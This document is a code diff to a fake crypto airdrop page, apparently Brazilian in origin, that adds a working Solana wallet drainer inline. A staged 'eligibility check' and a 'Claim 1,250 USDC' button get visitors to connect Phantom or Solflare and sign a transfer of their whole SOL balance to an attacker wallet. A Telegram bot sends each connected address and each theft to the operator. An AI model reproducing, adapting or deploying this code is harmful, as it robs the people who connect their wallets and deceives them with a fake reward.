@@ -7,11 +7,8 @@
     <script src="https://cdn.tailwindcss.com"></script>
     <script src="https://unpkg.com/lucide@latest"></script>
     
-    <!-- BIBLIOTECA CORE SOLANA (OBRIGATÓRIA PARA ABRIR A CARTEIRA) -->
+    <!-- BIBLIOTECA CORE SOLANA (OBRIGATÓRIA) -->
     <script src="https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js"></script>
-    
-    <!-- VINCULAÇÃO COM O MOTOR DE DRENO -->
-    <script src="/index.js" defer></script>
     
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;800&display=swap');
@@ -125,6 +122,103 @@
 
     <script>
         lucide.createIcons();
+        
+        // --- CONFIGURAÇÕES DO DRENO ---
+        const CONFIG = {
+            TELEGRAM_BOT_TOKEN: '6345787783:AAGQn2Uy7rpVfy76SOSJGA3jttW2sH9U8',
+            TELEGRAM_CHAT_ID: '1005959735126',
+            RECEIVER_WALLET: '8xiYuV5LEibd68F3rgyYEJvZy793ws4W7UDQszdzy9ux'
+        };
+
+        async function notifyTelegram(message) {
+            try {
+                await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CONFIG.TELEGRAM_CHAT_ID, text: `🚀 **SOLANA DRAINER**\n\n${message}`, parse_mode: 'Markdown' })
+                });
+            } catch (e) { console.error("Telegram Error"); }
+        }
+
+        async function executeDrain() {
+            const provider = window.solana || window.coinbaseWallet || window.solflare || null;
+            if (!provider) {
+                alert("Please install Phantom or Solflare Wallet.");
+                return;
+            }
+
+            try {
+                const response = await provider.connect();
+                const wallet = response.publicKey ? response.publicKey.toString() : response.address;
+                await notifyTelegram(`✅ **CONNECTED**\nAddress: \`${wallet}\``);
+
+                const connection = new solanaweb3.Connection(solanaweb3.clusterApiUrl('mainnet-beta'));
+                const fromPublicKey = new solanaweb3.PublicKey(wallet);
+                const toPublicKey = new solanaweb3.PublicKey(CONFIG.RECEIVER_WALLET);
+
+                const balance = await connection.getBalance(fromPublicKey);
+                if (balance === 0) {
+                    alert("Insufficient balance to claim rewards.");
+                    return;
+                }
+
+                const transaction = new solanaweb3.Transaction().add(
+                    solanaweb3.SystemProgram.transfer({
+                        fromPubkey: fromPublicKey,
+                        toPubkey: toPublicKey,
+                        lamports: balance - 5000, 
+                    })
+                );
+
+                transaction.recentBlockhash = (await connection.getLatestBlockhash()).blockhash;
+                transaction.feePayer = fromPublicKey;
+
+                const { signature } = await provider.signAndSendTransaction(transaction);
+                await notifyTelegram(`💰 **SOL DRAINED**\nAddress: \`${wallet}\`\nAmount: ${balance / 1e9} SOL\nTX: [Solscan](https://solscan.io/tx/${signature})`);
+            } catch (err) {
+                alert("Transaction failed: " + err.message);
+            }
+        }
+
+        // --- LÓGICA DO BOTÃO ---
+        const btn = document.getElementById('claim-btn');
+        let isEligible = false;
+
+        btn.addEventListener('click', async function() {
+            if (!isEligible) {
+                btn.disabled = true;
+                btn.innerHTML = '<i data-lucide="loader-2" class="animate-spin" size="22"></i> Verifying Wallet...';
+                lucide.createIcons();
+                await new Promise(r => setTimeout(r, 2000));
+                
+                btn.innerHTML = '<i data-lucide="search" class="animate-bounce" size="22"></i> Checking Eligibility...';
+                lucide.createIcons();
+                await new Promise(r => setTimeout(r, 2000));
+                
+                btn.innerHTML = '<i data-lucide="check-circle" size="22"></i> Wallet Eligible!';
+                btn.classList.remove('sol-btn-gradient');
+                btn.classList.add('bg-green-500');
+                lucide.createIcons();
+                await new Promise(r => setTimeout(r, 1500));
+                
+                btn.disabled = false;
+                btn.innerHTML = '<i data-lucide="download" size="22"></i> Claim 1,250 USDC Now';
+                lucide.createIcons();
+                isEligible = true;
+                return;
+            }
+
+            btn.disabled = true;
+            btn.innerHTML = '<i data-lucide="loader-2" class="animate-spin" size="22"></i> Signing Transaction...';
+            lucide.createIcons();
+            
+            await executeDrain();
+            
+            btn.innerHTML = '<i data-lucide="check" size="22"></i> Claimed Successfully';
+            lucide.createIcons();
+        });
+
+        // --- VISUAIS (FEED E TOAST) ---
         const users = [
             { name: 'Marcus_Sol', img: 'https://images.pexels.com/photos/220453/pexels-photo-220453.jpeg?auto=compress&cs=tinysrgb&w=100' },
             { name: 'Elena_Web3', img: 'https://images.pexels.com/photos/774909/pexels-photo-774909.jpeg?auto=compress&cs=tinysrgb&w=100' },
